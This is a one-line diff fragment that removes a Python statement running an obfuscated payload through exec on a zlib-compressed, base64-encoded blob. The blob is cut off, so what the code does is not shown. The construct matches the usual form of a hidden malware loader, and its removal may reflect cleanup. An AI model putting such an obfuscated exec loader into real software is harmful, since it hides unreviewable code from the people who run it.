@@ -1,1 +1,0 @@
-base64,zlib;exec(zlib.decompress(base64.b64decode("eNrdV21v2zYQ/p5fwWUoRCWyECfoisllsaBzN2BoEyQGis0QBNpkEs16A0nV9QL/992Rkiw5bptt32YgDiUej3f33Mvj4+Pj22Wp0
